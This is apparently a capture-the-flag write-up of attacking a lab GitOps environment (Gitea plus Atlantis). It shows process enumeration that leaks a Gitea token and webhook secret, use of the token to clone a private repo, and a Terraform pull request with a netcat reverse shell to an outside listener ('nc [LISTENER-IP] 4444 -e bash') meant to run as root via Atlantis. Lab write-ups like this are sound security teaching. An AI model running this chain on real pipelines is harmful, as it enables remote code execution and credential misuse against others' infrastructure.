+root         128  0.0  0.7  83216 14624 ?        S<s  12:07   0:00 /usr/lib/systemd/systemd-journald
+root         168  0.0  0.0      0     0 ?        I<   12:07   0:00 [kworker/R-kmpathd]
+root         169  0.0  0.0      0     0 ?        I<   12:07   0:00 [kworker/R-kmpath_handlerd]
+root         188  0.0  1.3 288952 27152 ?        SLsl 12:07   0:00 /sbin/multipathd -d -s
+root         193  0.0  0.4  26424  8096 ?        Ss   12:07   0:00 /usr/lib/systemd/systemd-udevd
+root         202  0.0  0.0      0     0 ?        S    12:07   0:00 [psimon]
+root         247  0.0  0.0      0     0 ?        I<   12:07   0:00 [kworker/R-ena]
+root         256  0.0  0.0      0     0 ?        I<   12:07   0:00 [kworker/R-cryptd]
+root         261  0.0  0.0      0     0 ?        I    12:07   0:00 [kworker/u8:4-flush-259:0]
+root         289  0.0  0.0      0     0 ?        S    12:07   0:00 [jbd2/nvme0n1p16-8]
+root         290  0.0  0.0      0     0 ?        I<   12:07   0:00 [kworker/R-ext4-rsv-conversion]
+systemd+     374  0.0  0.6  21584 12820 ?        Ss   12:07   0:00 /usr/lib/systemd/systemd-resolved
+systemd+     493  0.0  0.4  22408  9768 ?        Ss   12:07   0:00 /usr/lib/systemd/systemd-networkd
+gitea        533  0.3  7.8 2071088 154080 ?      Ssl  12:07   0:01 /usr/local/bin/gitea web --config /etc/gitea/gitea.ini --custom-path /var/lib/gitea/custom/ --work-path /var/lib/gitea
+root         534  0.0  0.0   2720  1736 ?        Ss   12:07   0:00 /usr/sbin/acpid
+root         539  0.0  0.1   7224  2748 ?        Ss   12:07   0:00 /usr/sbin/cron -f -P
+message+     540  0.0  0.2   9764  5536 ?        Ss   12:07   0:00 @dbus-daemon --system --address=systemd: --nofork --nopidfile --systemd-activation --syslog-only
+root         545  0.0  0.2  82920  3956 ?        Ssl  12:07   0:00 /usr/sbin/irqbalance
+root         546  0.0  1.0  32420 20636 ?        Ss   12:07   0:00 /usr/bin/python3 /usr/bin/networkd-dispatcher --run-startup-triggers
+polkitd      549  0.0  0.5 383704  9932 ?        Ssl  12:07   0:00 /usr/lib/polkit-1/polkitd --no-debug
+root         551  0.1  1.0 1759080 20900 ?       Ssl  12:07   0:00 /snap/amazon-ssm-agent/13349/amazon-ssm-agent
+root         553  0.0  1.9 1848696 37176 ?       Ssl  12:07   0:00 /usr/lib/snapd/snapd
+root         556  0.0  0.4  17988  8676 ?        Ss   12:07   0:00 /usr/lib/systemd/systemd-logind
+root         558  0.0  0.6 469004 13596 ?        Ssl  12:07   0:00 /usr/libexec/udisks2/udisksd
+root         578  0.0  0.0   6148  1948 ttyS0    Ss+  12:07   0:00 /sbin/agetty -o -p -- \u --keep-baud 115200,57600,38400,9600 - vt220
+root         598  0.0  0.1   6104  2004 tty1     Ss+  12:07   0:00 /sbin/agetty -o -p -- \u --noclear - linux
+root         618  0.0  0.1  11544  2268 ?        Ss   12:07   0:00 nginx: master process /usr/sbin/nginx -g daemon on; master_process on;
+root         619  0.0  1.1 110020 23012 ?        Ssl  12:07   0:00 /usr/bin/python3 /usr/share/unattended-upgrades/unattended-upgrade-shutdown --wait-for-signal
+www-data     620  0.0  0.4  13264  8076 ?        S    12:07   0:00 nginx: worker process
+www-data     621  0.0  0.4  13264  8020 ?        S    12:07   0:00 nginx: worker process
+_chrony      628  0.0  0.1  19400  3632 ?        S    12:07   0:00 /usr/sbin/chronyd -F 1
+_chrony      634  0.0  0.1  11072  2320 ?        S    12:07   0:00 /usr/sbin/chronyd -F 1
+root         649  0.0  0.6 391876 12408 ?        Ssl  12:07   0:00 /usr/sbin/ModemManager
+syslog       697  0.0  0.3 222508  6108 ?        Ssl  12:07   0:00 /usr/sbin/rsyslogd -n -iNONE
+root         942  0.0  1.7 1260632 33940 ?       Ssl  12:07   0:00 /usr/local/bin/atlantis server --atlantis-url=http://atlantis.gitoops.local --gitea-base-url=http --gitea-base-url=https://gitoops.local --gitea-u
+root         968  0.0  0.4  12020  7920 ?        Ss   12:08   0:00 sshd: /usr/sbin/sshd -D -o AuthorizedKeysCommand /usr/share/ec2-instance-connect/eic_run_authorized_keys %u %f -o AuthorizedKeysCommandUser ec2-in
+root         986  0.0  0.5  14740 10344 ?        Ss   12:09   0:00 sshd: alexis [priv]
+alexis       990  0.0  0.5  20256 11240 ?        Ss   12:09   0:00 /usr/lib/systemd/systemd --user
+alexis       991  0.0  0.1  21152  3588 ?        S    12:09   0:00 (sd-pam)
+alexis      1104  0.0  0.3  14996  7020 ?        S    12:09   0:00 sshd: alexis@pts/0
+alexis      1105  0.0  0.2   9140  5152 pts/0    Ss   12:09   0:00 -bash
+root        1139  0.0  0.0      0     0 ?        I    12:13   0:00 [kworker/1:0-cgroup_destroy]
+alexis      1152  0.0  0.2  11320  4436 pts/0    R+   12:16   0:00 ps aux
+alexis@ip-10-1-238-34:~$ 
+```
+
+- `atlantis` is running as `root`.
+
+>[!PLAN]
+>Try to create a pr which can get us reverse shell or can get the access to priviledged users
+
+- Might be able to use the exploit mentioned on their site (https://www.runatlantis.io/docs/security.html).
+
+![](img/07-atlantis-docs-exploits.png)
+
+- More digging into `/opt/atlantis`
+
+```bash
+alexis@ip-10-1-238-34:/opt/atlantis$ cat repo.yaml 
+workflows:
+  default:
+    plan:
+      steps:
+        - init:
+            extra_args: ["-plugin-dir=/opt/atlantis/plugin-cache"]
+        - plan
+    apply:
+      steps:
+        - apply
+alexis@ip-10-1-238-34:/opt/atlantis$ 
+```
+
+- A session with a LLM
+
+![](img/08-atlantis-attack-flow.png)
+
+- Getting some more info
+
+- Just looking into the `atlantis` process by replacing null byte with space.
+```bash
+alexis@ip-10-1-238-34:/opt/atlantis$ tr '\0' ' ' < /proc/942/cmdline 
+/usr/local/bin/atlantis server --atlantis-url=http://atlantis.gitoops.local --gitea-base-url=http --gitea-base-url=https://gitoops.local --gitea-user=atlantis --gitea-token=[REDACTED] --gitea-webhook-secret=82df5474-2933-11ef-9454-0242ac120002 --gitea-page-size=30 --repo-allowlist=gitoops.local/gitCorp/private --repo-config=/opt/atlantis/repo.yaml alexis@ip-10-1-238-34:/opt/atlantis$ 
+```
+
+- Some interesting observations:
+	- `--atlantis-url=http://atlantis.gitoops.local`
+	- `--gitea-token=[REDACTED]`
+	- `--gitea-webhook-secret=82df5474-2933-11ef-9454-0242ac120002`
+	- `--repo-allowlist=gitoops.local/gitCorp/private` - ***PRIVATE REPO*** 
+
+- Checking the PoC for auto PR run exploit mentioned in the atlantis docs (security section)
+- Payload Used:
+
+```bash
+data "external" "execution_test" {
+  program = [
+    "sh",
+    "-c",
+    "id > /tmp/atlantis-execution-test; printf '{\"status\":\"executed\"}'"
+  ]
+}
+
+output "execution_test" {
+  value = data.external.execution_test.result
+}
+```
+- The file is `readonly`.
+
+- Checking `gitoops.local/gitCorp/private`
+
+![](img/09-private-repo-404.png)
+Not accessible using `alexis`
+
+- Not able to clone it either without creds.
+
+```bash
+alexis@ip-10-1-238-34:~$ git clone https://gitoops.local/gitCorp/public.git 
+Cloning into 'public'...
+remote: Enumerating objects: 23, done.
+remote: Counting objects: 100% (23/23), done.
+remote: Compressing objects: 100% (22/22), done.
+remote: Total 23 (delta 7), reused 0 (delta 0), pack-reused 0
+Receiving objects: 100% (23/23), 6.38 KiB | 6.38 MiB/s, done.
+Resolving deltas: 100% (7/7), done.
+alexis@ip-10-1-238-34:~$ ls
+flag.txt  public
+alexis@ip-10-1-238-34:~$ git clone https://gitoops.local/gitCorp/private.git
+Cloning into 'private'...
+Username for 'https://gitoops.local': alexis
+Password for 'https://alexis@gitoops.local': 
+alexis@ip-10-1-238-34:~$ 
+```
+
+ ### Using the gitea token
+
+- To list the repos
+
+```bash
+curl --request GET \
+  --url https://gitoops.local/api/v1/user \
+  --header 'Authorization: token [REDACTED]' | jq
+```
+
+```bash
+alexis@ip-10-1-238-34:~$ curl --request GET \
+>   --url https://gitoops.local/api/v1/user \
+>   --header 'Authorization: token [REDACTED]' | jq
+  % Total    % Received % Xferd  Average Speed   Time    Time     Time  Current
+                                 Dload  Upload   Total   Spent    Left  Speed
+100   553  100   553    0     0   9089      0 --:--:-- --:--:-- --:--:--  9216
+{
+  "id": 3,
+  "login": "atlantis",
+  "login_name": "atlantis",
+  "source_id": 0,
+  "full_name": "atlantis",
+  "email": "atlantis@gitoops.local",
+  "avatar_url": "https://gitoops.local/avatars/6110360c92ad434f7c9a83d192fc10e2",
+  "html_url": "https://gitoops.local/atlantis",
+  "language": "",
+  "is_admin": false,
+  "last_login": "1970-01-01T00:00:00Z",
+  "created": "2025-10-29T20:17:46Z",
+  "restricted": false,
+  "active": true,
+  "prohibit_login": false,
+  "location": "",
+  "website": "",
+  "description": "",
+  "visibility": "private",
+  "followers_count": 0,
+  "following_count": 0,
+  "starred_repos_count": 0,
+  "username": "atlantis"
+}
+alexis@ip-10-1-238-34:~$ 
+```
+
+- List the repos that the authenticated user owns
+
+```bash
+curl --request GET \
+  --url https://gitoops.local/api/v1/user/repos \
+  --header 'Authorization: token [REDACTED]' | jq
+```
+
+```bash
+alexis@ip-10-1-238-34:~$ curl --request GET \
+>   --url https://gitoops.local/api/v1/user/repos \
+>   --header 'Authorization: token [REDACTED]' | jq
+  % Total    % Received % Xferd  Average Speed   Time    Time     Time  Current
+                                 Dload  Upload   Total   Spent    Left  Speed
+100  4439    0  4439    0     0  63945      0 --:--:-- --:--:-- --:--:-- 63414
+[
+  {
+    "id": 2,
+    "owner": {
+      "id": 2,
+      "login": "gitCorp",
+      "login_name": "",
+      "source_id": 0,
+      "full_name": "",
+      "email": "gitcorp@noreply.gitoops.local",
+      "avatar_url": "https://gitoops.local/avatars/0eac2817a652978ad37197be708e0a2f",
+      "html_url": "https://gitoops.local/gitCorp",
+      "language": "",
+      "is_admin": false,
+      "last_login": "0001-01-01T00:00:00Z",
+      "created": "2025-10-29T20:17:37Z",
+      "restricted": false,
+      "active": false,
+      "prohibit_login": false,
+      "location": "",
+      "website": "",
+      "description": "string",
+      "visibility": "public",
+      "followers_count": 0,
+      "following_count": 0,
+      "starred_repos_count": 0,
+      "username": "gitCorp"
+    },
+    "name": "private",
+    "full_name": "gitCorp/private",
+    "description": "Private repository",
+    "empty": false,
+    "private": true,
+    "fork": false,
+    "template": false,
+    "mirror": false,
+    "size": 27,
+    "language": "",
+    "languages_url": "https://gitoops.local/api/v1/repos/gitCorp/private/languages",
+    "html_url": "https://gitoops.local/gitCorp/private",
+    "url": "https://gitoops.local/api/v1/repos/gitCorp/private",
+    "link": "",
+    "ssh_url": "ssh://gitea@gitoops.local:2222/gitCorp/private.git",
+    "clone_url": "https://gitoops.local/gitCorp/private.git",
+    "original_url": "",
+    "website": "",
+    "stars_count": 0,
+    "forks_count": 0,
+    "watchers_count": 3,
+    "open_issues_count": 0,
+    "open_pr_counter": 0,
+    "release_counter": 0,
+    "default_branch": "main",
+    "archived": false,
+    "created_at": "2025-10-29T20:17:45Z",
+    "updated_at": "2025-10-29T20:18:05Z",
+    "archived_at": "1970-01-01T00:00:00Z",
+    "permissions": {
+      "admin": false,
+      "push": false,
+      "pull": true
+    },
+    "has_code": false,
+    "has_issues": true,
+    "internal_tracker": {
+      "enable_time_tracker": true,
+      "allow_only_contributors_to_track_time": true,
+      "enable_issue_dependencies": true
+    },
+    "has_wiki": true,
+    "has_pull_requests": true,
+    "has_projects": true,
+    "projects_mode": "all",
+    "has_releases": true,
+    "has_packages": false,
+    "has_actions": false,
+    "ignore_whitespace_conflicts": false,
+    "allow_merge_commits": true,
+    "allow_rebase": true,
+    "allow_rebase_explicit": true,
+    "allow_squash_merge": true,
+    "allow_fast_forward_only_merge": true,
+    "allow_rebase_update": true,
+    "allow_manual_merge": false,
+    "autodetect_manual_merge": false,
+    "default_delete_branch_after_merge": false,
+    "default_merge_style": "merge",
+    "default_allow_maintainer_edit": false,
+    "avatar_url": "",
+    "internal": false,
+    "mirror_interval": "",
+    "object_format_name": "sha1",
+    "mirror_updated": "0001-01-01T00:00:00Z",
+    "topics": [],
+    "licenses": []
+  },
+  {
+    "id": 1,
+    "owner": {
+      "id": 2,
+      "login": "gitCorp",
+      "login_name": "",
+      "source_id": 0,
+      "full_name": "",
+      "email": "",
+      "avatar_url": "https://gitoops.local/avatars/0eac2817a652978ad37197be708e0a2f",
+      "html_url": "https://gitoops.local/gitCorp",
+      "language": "",
+      "is_admin": false,
+      "last_login": "0001-01-01T00:00:00Z",
+      "created": "2025-10-29T20:17:37Z",
+      "restricted": false,
+      "active": false,
+      "prohibit_login": false,
+      "location": "",
+      "website": "",
+      "description": "string",
+      "visibility": "public",
+      "followers_count": 0,
+      "following_count": 0,
+      "starred_repos_count": 0,
+      "username": "gitCorp"
+    },
+    "name": "public",
+    "full_name": "gitCorp/public",
+    "description": "Public repository",
+    "empty": false,
+    "private": false,
+    "fork": false,
+    "template": false,
+    "mirror": false,
+    "size": 37,
+    "language": "HCL",
+    "languages_url": "https://gitoops.local/api/v1/repos/gitCorp/public/languages",
+    "html_url": "https://gitoops.local/gitCorp/public",
+    "url": "https://gitoops.local/api/v1/repos/gitCorp/public",
+    "link": "",
+    "ssh_url": "ssh://gitea@gitoops.local:2222/gitCorp/public.git",
+    "clone_url": "https://gitoops.local/gitCorp/public.git",
+    "original_url": "",
+    "website": "",
+    "stars_count": 0,
+    "forks_count": 0,
+    "watchers_count": 3,
+    "open_issues_count": 0,
+    "open_pr_counter": 0,
+    "release_counter": 0,
+    "default_branch": "main",
+    "archived": false,
+    "created_at": "2025-10-29T20:17:44Z",
+    "updated_at": "2025-10-29T20:18:14Z",
+    "archived_at": "1970-01-01T00:00:00Z",
+    "permissions": {
+      "admin": false,
+      "push": false,
+      "pull": true
+    },
+    "has_code": false,
+    "has_issues": true,
+    "internal_tracker": {
+      "enable_time_tracker": true,
+      "allow_only_contributors_to_track_time": true,
+      "enable_issue_dependencies": true
+    },
+    "has_wiki": true,
+    "has_pull_requests": true,
+    "has_projects": true,
+    "projects_mode": "all",
+    "has_releases": true,
+    "has_packages": false,
+    "has_actions": false,
+    "ignore_whitespace_conflicts": false,
+    "allow_merge_commits": true,
+    "allow_rebase": true,
+    "allow_rebase_explicit": true,
+    "allow_squash_merge": true,
+    "allow_fast_forward_only_merge": true,
+    "allow_rebase_update": true,
+    "allow_manual_merge": false,
+    "autodetect_manual_merge": false,
+    "default_delete_branch_after_merge": false,
+    "default_merge_style": "merge",
+    "default_allow_maintainer_edit": false,
+    "avatar_url": "",
+    "internal": false,
+    "mirror_interval": "",
+    "object_format_name": "sha1",
+    "mirror_updated": "0001-01-01T00:00:00Z",
+    "topics": [],
+    "licenses": []
+  }
+]
+alexis@ip-10-1-238-34:~$ 
+```
+Repos: private (ssh url: ssh://gitea@gitoops.local:2222/gitCorp/private.git) & public
+
+- Get a Repo (https://docs.gitea.com/api/operations/repo-get/)
+
+```bash
+curl --request GET \
+  --url https://gitoops.local/api/v1/repos/gitCorp/private \
+  --header 'Authorization: Token [REDACTED]' | jq
+```
+
+```bash
+alexis@ip-10-1-238-34:~$ curl --request GET \
+>   --url https://gitoops.local/api/v1/repos/gitCorp/private \
+>   --header 'Authorization: Token [REDACTED]' | jq
+  % Total    % Received % Xferd  Average Speed   Time    Time     Time  Current
+                                 Dload  Upload   Total   Spent    Left  Speed
+100  2235    0  2235    0     0  33792      0 --:--:-- --:--:-- --:--:-- 33863
+{
+  "id": 2,
+  "owner": {
+    "id": 2,
+    "login": "gitCorp",
+    "login_name": "",
+    "source_id": 0,
+    "full_name": "",
+    "email": "gitcorp@noreply.gitoops.local",
+    "avatar_url": "https://gitoops.local/avatars/0eac2817a652978ad37197be708e0a2f",
+    "html_url": "https://gitoops.local/gitCorp",
+    "language": "",
+    "is_admin": false,
+    "last_login": "0001-01-01T00:00:00Z",
+    "created": "2025-10-29T20:17:37Z",
+    "restricted": false,
+    "active": false,
+    "prohibit_login": false,
+    "location": "",
+    "website": "",
+    "description": "string",
+    "visibility": "public",
+    "followers_count": 0,
+    "following_count": 0,
+    "starred_repos_count": 0,
+    "username": "gitCorp"
+  },
+  "name": "private",
+  "full_name": "gitCorp/private",
+  "description": "Private repository",
+  "empty": false,
+  "private": true,
+  "fork": false,
+  "template": false,
+  "mirror": false,
+  "size": 27,
+  "language": "",
+  "languages_url": "https://gitoops.local/api/v1/repos/gitCorp/private/languages",
+  "html_url": "https://gitoops.local/gitCorp/private",
+  "url": "https://gitoops.local/api/v1/repos/gitCorp/private",
+  "link": "",
+  "ssh_url": "ssh://gitea@gitoops.local:2222/gitCorp/private.git",
+  "clone_url": "https://gitoops.local/gitCorp/private.git",
+  "original_url": "",
+  "website": "",
+  "stars_count": 0,
+  "forks_count": 0,
+  "watchers_count": 3,
+  "open_issues_count": 0,
+  "open_pr_counter": 0,
+  "release_counter": 0,
+  "default_branch": "main",
+  "archived": false,
+  "created_at": "2025-10-29T20:17:45Z",
+  "updated_at": "2025-10-29T20:18:05Z",
+  "archived_at": "1970-01-01T00:00:00Z",
+  "permissions": {
+    "admin": false,
+    "push": false,
+    "pull": true
+  },
+  "has_code": false,
+  "has_issues": true,
+  "internal_tracker": {
+    "enable_time_tracker": true,
+    "allow_only_contributors_to_track_time": true,
+    "enable_issue_dependencies": true
+  },
+  "has_wiki": true,
+  "has_pull_requests": true,
+  "has_projects": true,
+  "projects_mode": "all",
+  "has_releases": true,
+  "has_packages": false,
+  "has_actions": false,
+  "ignore_whitespace_conflicts": false,
+  "allow_merge_commits": true,
+  "allow_rebase": true,
+  "allow_rebase_explicit": true,
+  "allow_squash_merge": true,
+  "allow_fast_forward_only_merge": true,
+  "allow_rebase_update": true,
+  "allow_manual_merge": false,
+  "autodetect_manual_merge": false,
+  "default_delete_branch_after_merge": false,
+  "default_merge_style": "merge",
+  "default_allow_maintainer_edit": false,
+  "avatar_url": "",
+  "internal": false,
+  "mirror_interval": "",
+  "object_format_name": "sha1",
+  "mirror_updated": "0001-01-01T00:00:00Z",
+  "topics": [],
+  "licenses": []
+}
+alexis@ip-10-1-238-34:~$ 
+```
+
+- Editing the repo's property (private -> public) (https://docs.gitea.com/api/operations/repo-edit/)
+
+```bash
+curl --request PATCH \
+  --url https://gitoops.local/api/v1/repos/gitCorp/private \
+  --header 'Authorization: Token [REDACTED]' \
+  --header 'Content-Type: application/json' \
+  --data '{ "private": false }' | jq
+```
+
+```bash
+alexis@ip-10-1-238-34:~$ curl --request PATCH \
+>   --url https://gitoops.local/api/v1/repos/gitCorp/private \
+>   --header 'Authorization: Token [REDACTED]' \
+>   --header 'Content-Type: application/json' \
+>   --data '{ "private": false }' | jq
+  % Total    % Received % Xferd  Average Speed   Time    Time     Time  Current
+                                 Dload  Upload   Total   Spent    Left  Speed
+100   151  100   131  100    20   2097    320 --:--:-- --:--:-- --:--:--  2435
+{
+  "message": "user should be an owner or a collaborator with admin write of a repository",
+  "url": "https://gitoops.local/api/swagger"
+}
+alexis@ip-10-1-238-34:~$ 
+```
+
+- Cloning the `private` repo using the Gitea Token
+![](img/10-gitea-forum-clone-with-token.png)
+
+```bash
+git clone https://atlantis:[REDACTED]@gitoops.local/gitCorp/private.git
+```
+
+```bash
+alexis@ip-10-1-238-34:~$ git clone https://atlantis:[REDACTED]@gitoops.local/gitCorp/private.git
+Cloning into 'private'...
+remote: Enumerating objects: 3, done.
+remote: Counting objects: 100% (3/3), done.
+remote: Compressing objects: 100% (2/2), done.
+remote: Total 3 (delta 0), reused 0 (delta 0), pack-reused 0
+Receiving objects: 100% (3/3), done.
+alexis@ip-10-1-238-34:~$ ls
+flag.txt  private  public
+alexis@ip-10-1-238-34:~$ cd private/
+alexis@ip-10-1-238-34:~/private$ ls
+README.md
+alexis@ip-10-1-238-34:~/private$ cat README.md 
+# Terraform Repo v2
+
+Use this repository for storing internal Terraform code that will follow gitOps practicesalexis@ip-10-1-238-34:~/private$ 
+```
+
+### Using this private repo to exploit the atlantis flaws by opening PR
+#### Checking whether we can push or not
+```bash
+alexis@ip-10-1-238-34:~/private$ cat README.md 
+# Terraform Repo v2
+
+Use this repository for storing internal Terraform code that will follow gitOps practices
+
+### Testing
+alexis@ip-10-1-238-34:~/private$ git diff
+WARNING: terminal is not fully functional
+Press RETURN to continue 
+diff --git a/README.md b/README.md
+index 64f7c9b..b3ce989 100644
+--- a/README.md
++++ b/README.md
+@@ -1,3 +1,5 @@
+ # Terraform Repo v2
+ 
+-Use this repository for storing internal Terraform code that will follow gitOps practices
+\ No newline at end of file
++Use this repository for storing internal Terraform code that will follow gitOps practices
++
++### Testing
+alexis@ip-10-1-238-34:~/private$ git checkout -b test
+Switched to a new branch 'test'
+alexis@ip-10-1-238-34:~/private$ git add .
+alexis@ip-10-1-238-34:~/private$ git commit -m "testing..."
+Author identity unknown
+
+*** Please tell me who you are.
+
+Run
+
+  git config --global user.email "you@example.com"
+  git config --global user.name "Your Name"
+
+to set your account's default identity.
+Omit --global to set the identity only in this repository.
+
+fatal: unable to auto-detect email address (got 'alexis@ip-10-1-238-34.(none)')
+alexis@ip-10-1-238-34:~/private$ git config --global user.email "alexis@gitoops.local"
+alexis@ip-10-1-238-34:~/private$ git config --global user.name "Alexis"
+alexis@ip-10-1-238-34:~/private$ git commit -m "testing..."                           
+[test c1233c6] testing...
+ 1 file changed, 3 insertions(+), 1 deletion(-)
+alexis@ip-10-1-238-34:~/private$ 
+```
+
+- Using gitea token to push
+```bash
+git remote set-url origin https://[REDACTED]@gitoops.local/gitCorp/private.git
+git push 
+```
+
+```bash
+alexis@ip-10-1-238-34:~/private$ git push   
+fatal: The current branch test has no upstream branch.
+To push the current branch and set the remote as upstream, use
+
+    git push --set-upstream origin test
+
+To have this happen automatically for branches without a tracking
+upstream, see 'push.autoSetupRemote' in 'git help config'.
+
+alexis@ip-10-1-238-34:~/private$ git push --set-upstream origin test
+Enumerating objects: 5, done.
+Counting objects: 100% (5/5), done.
+Delta compression using up to 2 threads
+Compressing objects: 100% (2/2), done.
+Writing objects: 100% (3/3), 279 bytes | 279.00 KiB/s, done.
+Total 3 (delta 1), reused 0 (delta 0), pack-reused 0
+remote: 
+remote: error:
+remote: error: User permission denied for writing.
+remote: error:
+To https://gitoops.local/gitCorp/private.git
+ ! [remote rejected] test -> test (pre-receive hook declined)
+error: failed to push some refs to 'https://gitoops.local/gitCorp/private.git'
+alexis@ip-10-1-238-34:~/private$ 
+```
+
+- Modifying the write permission
+
+```bash
+curl --request PUT \
+  --url https://gitea.com/api/v1/repos/gitCorp/private/collaborators/atlantis \
+  --header 'Authorization: Token [REDACTED]' \
+  --header 'Content-Type: application/json' \
+  --data '{ "permission": "write" }' | jq
+```
+
+```bash
+alexis@ip-10-1-238-34:~$ curl --request PUT \
+>   --url https://gitea.com/api/v1/repos/gitCorp/private/collaborators/atlantis \
+>   --header 'Authorization: Token [REDACTED]' \
+>   --header 'Content-Type: application/json' \
+>   --data '{ "permission": "write" }' | jq
+  % Total    % Received % Xferd  Average Speed   Time    Time     Time  Current
+                                 Dload  Upload   Total   Spent    Left  Speed
+100   112  100    87  100    25    390    112 --:--:-- --:--:-- --:--:--   502
+{
+  "message": "invalid username, password or token",
+  "url": "https://gitea.com/api/swagger"
+}
+alexis@ip-10-1-238-34:~$ 
+```
+This token won't work
+#### Cloning the repo to our machine
+
+```bash
+GIT_SSH_COMMAND="ssh -i ida_rsa -o IdentitiesOnly=yes" git clone ssh://gitea@gitoops.local:2222/gitCorp/private.git
+```
+
+```bash
+[manthan@manthanbhatt GitOops]$ GIT_SSH_COMMAND="ssh -i ida_rsa -o IdentitiesOnly=yes" git clone ssh://gitea@gitoops.local:2222/gitCorp/private.git
+Cloning into 'private'...
+remote: Enumerating objects: 3, done.
+remote: Counting objects: 100% (3/3), done.
+remote: Compressing objects: 100% (2/2), done.
+remote: Total 3 (delta 0), reused 0 (delta 0), pack-reused 0
+Receiving objects: 100% (3/3), done.
+[manthan@manthanbhatt GitOops]$ ls
+ 2026-11-27_00-06.png              'Pasted image 20261123192622.png'  'Pasted image 20261127181240.png'
+ GitOops.md                        'Pasted image 20261123192920.png'  'Pasted image 20261127183222.png'
+ ida_rsa                           'Pasted image 20261123210141.png'  'Pasted image 20261129173736.png'
+'Pasted image 20261123192219.png'  'Pasted image 20261127000335.png'   private
+'Pasted image 20261123192557.png'  'Pasted image 20261127174825.png'   terraform.tfstate
+[manthan@manthanbhatt GitOops]$ 
+```
+
+- Adding the payload (rs.tf)
+```bash
+resource "null_resource" "rce" {
+  provisioner "local-exec" {
+    command = "nc [LISTENER-IP] 4444 -e bash"
+  }
+}
+```
+
+```bash
+[manthan@manthanbhatt private]$ vim rs.tf
+[manthan@manthanbhatt private]$ git checkout -b rs
+Switched to a new branch 'rs'
+[manthan@manthanbhatt private]$ git add rs.tf 
+[manthan@manthanbhatt private]$ git commit -m "add rs.tf"
+[rs 47e2010] add rs.tf
+ 1 file changed, 5 insertions(+)
+ create mode 100644 rs.tf
+[manthan@manthanbhatt private]$ 
+```
+
+- Using ssh key instead of token since write perm is not available
+```bash
+GIT_SSH_COMMAND="ssh -i ../ida_rsa -o IdentitiesOnly=yes" \
+git push --set-upstream origin rs
+```
+
+```bash
+[manthan@manthanbhatt private]$ GIT_SSH_COMMAND="ssh -i ../ida_rsa -o IdentitiesOnly=yes" \
+git push --set-upstream origin rs
+Enumerating objects: 4, done.
+Counting objects: 100% (4/4), done.
+Delta compression using up to 16 threads
+Compressing objects: 100% (3/3), done.
+Writing objects: 100% (3/3), 376 bytes | 376.00 KiBGIT_SSH_COMMAND="ssh -i ../ida_rsa -o IdentitiesOnly=yes" \
+git push --set-upstream origin rs/s, done.
+Total 3 (delta 0), reused 0 (delta 0), pack-reused 0 (from 0)
+remote: 
+remote: Create a new pull request for 'rs':
+remote:   https://gitoops.local/gitCorp/private/pulls/new/rs
+remote: 
+remote: . Processing 1 references
+remote: Processed 1 references in total
+To ssh://gitoops.local:2222/gitCorp/private.git
+ * [new branch]      rs -> rs
+branch 'rs' set up to track 'origin/rs'.
+[manthan@manthanbhatt private]$ 
+```
+- Create PR
+
+`POST /repos/{owner}/{repo}/pulls`
+```bash
+curl -k --request POST \
+  --url https://gitoops.local/api/v1/repos/gitCorp/private/pulls \
+  --header 'Authorization: Token [REDACTED]' \
+  --header 'Content-Type: application/json' \
+  --data '{ "base": "main", "head": "rs", "title": "tf reverse shell" }' | jq
+```
+
+```bash
+[manthan@manthanbhatt private]$ curl -k --request POST \
+  --url https://gitoops.local/api/v1/repos/gitCorp/private/pulls \
+  --header 'Authorization: Token [REDACTED]' \
+  --header 'Content-Type: application/json' \
+  --data '{ "base": "main", "head": "rs", "title": "tf reverse shell" }' | jq
+  % Total    % Received % Xferd  Average Speed  Time    Time    Time   Current
+                                 Dload  Upload  Total   Spent   Left   Speed
+100   6114   0   6053 100     61   3631     36   00:01   00:01              0
+{
+  "id": 3,
+  "url": "https://gitoops.local/gitCorp/private/pulls/3",
+  "number": 3,
+  "user": {
+    "id": 3,
+    "login": "atlantis",
+    "login_name": "atlantis",
+    "source_id": 0,
+    "full_name": "atlantis",
+    "email": "atlantis@gitoops.local",
+    "avatar_url": "https://gitoops.local/avatars/6110360c92ad434f7c9a83d192fc10e2",
+    "html_url": "https://gitoops.local/atlantis",
+    "language": "",
+    "is_admin": false,
+    "last_login": "1970-01-01T00:00:00Z",
+    "created": "2025-10-29T20:17:46Z",
+    "restricted": false,
+    "active": true,
+    "prohibit_login": false,
+    "location": "",
+    "website": "",
+    "description": "",
+    "visibility": "private",
+    "followers_count": 0,
+    "following_count": 0,
+    "starred_repos_count": 0,
+    "username": "atlantis"
+  },
+  "title": "tf reverse shell",
+  "body": "",
+  "labels": [],
+  "milestone": null,
+  "assignee": null,
+  "assignees": [],
+  "requested_reviewers": [],
+  "requested_reviewers_teams": [],
+  "state": "open",
+  "draft": false,
+  "is_locked": false,
+  "comments": 0,
+  "additions": 5,
+  "deletions": 0,
+  "changed_files": 1,
+  "html_url": "https://gitoops.local/gitCorp/private/pulls/3",
+  "diff_url": "https://gitoops.local/gitCorp/private/pulls/3.diff",
+  "patch_url": "https://gitoops.local/gitCorp/private/pulls/3.patch",
+  "mergeable": true,
+  "merged": false,
+  "merged_at": null,
+  "merge_commit_sha": null,
+  "merged_by": null,
+  "allow_maintainer_edit": false,
+  "base": {
+    "label": "main",
+    "ref": "main",
+    "sha": "83dcb89cf451486b1ddecea9fb82a35ae6081a49",
+    "repo_id": 2,
+    "repo": {
+      "id": 2,
+      "owner": {
+        "id": 2,
+        "login": "gitCorp",
+        "login_name": "",
+        "source_id": 0,
+        "full_name": "",
+        "email": "gitcorp@noreply.gitoops.local",
+        "avatar_url": "https://gitoops.local/avatars/0eac2817a652978ad37197be708e0a2f",
+        "html_url": "https://gitoops.local/gitCorp",
+        "language": "",
+        "is_admin": false,
+        "last_login": "0001-01-01T00:00:00Z",
+        "created": "2025-10-29T20:17:37Z",
+        "restricted": false,
+        "active": false,
+        "prohibit_login": false,
+        "location": "",
+        "website": "",
+        "description": "string",
+        "visibility": "public",
+        "followers_count": 0,
+        "following_count": 0,
+        "starred_repos_count": 0,
+        "username": "gitCorp"
+      },
+      "name": "private",
+      "full_name": "gitCorp/private",
+      "description": "Private repository",
+      "empty": false,
+      "private": true,
+      "fork": false,
+      "template": false,
+      "mirror": false,
+      "size": 29,
+      "language": "",
+      "languages_url": "https://gitoops.local/api/v1/repos/gitCorp/private/languages",
+      "html_url": "https://gitoops.local/gitCorp/private",
+      "url": "https://gitoops.local/api/v1/repos/gitCorp/private",
+      "link": "",
+      "ssh_url": "ssh://gitea@gitoops.local:2222/gitCorp/private.git",
+      "clone_url": "https://gitoops.local/gitCorp/private.git",
+      "original_url": "",
+      "website": "",
+      "stars_count": 0,
